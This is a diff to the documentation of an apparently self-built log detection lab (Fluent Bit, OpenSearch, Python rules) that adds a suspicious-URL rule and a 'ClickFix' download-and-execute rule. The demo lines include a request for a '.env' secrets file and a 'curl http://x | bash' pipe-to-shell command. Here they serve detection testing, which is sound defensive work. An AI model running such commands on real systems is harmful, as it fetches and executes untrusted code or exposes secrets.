@@ -128,7 +128,26 @@ Fluent Bit  ──►  OpenSearch  ◄──  Detection engine (Python)
 | R005 | User added to sudo group | sudo/admin group change | high | 5 |
 | R006 | Root login via SSH | successful SSH login as `root` | high | 5 |
 | R007 | Off-hours login | successful login outside configurable hours | low | 5 |
-| R008 | Known-bad IP | `source.ip` in threat-intel blocklist | high | 6 |
+| R008 | Suspicious URL requested | web request to a sensitive path / scan pattern (nginx) | medium | + |
+| R009 | Download-and-execute (ClickFix) | shell command piping a download into a shell | high | + |
+| (R008 orig) | Known-bad IP | `source.ip` in threat-intel blocklist | high | 6 (skipped) |
+
+## Added rules (beyond the base set)
+
+R008 and R009 are extra detections added after the core stages, each needing a new
+log source on the lab VM:
+
+- **R008 Suspicious URL** — nginx access log (new `vm.nginx` input), parsed into
+  `url.path`, `http.*`, `user_agent.original`. Matches sensitive paths and scan
+  patterns via wildcard rules. Demo: `curl http://192.168.122.15/.env`.
+- **R009 ClickFix** — interactive shell commands logged to syslog by an
+  `/etc/profile.d` hook (tag `execsnoop`), parsed into `process.command_line`.
+  Matches download-and-execute patterns (`curl … | bash`) via regex rules. Demo:
+  run `curl http://x | bash` on the VM.
+
+The detector's `match` engine gained wildcard/regex support (`any_wildcard`,
+`any_regexp`) to drive these. The original spec's R008 (known-bad IP) was part of
+the optional Stage 6, which was skipped.
 
 ## Notes and risks
 
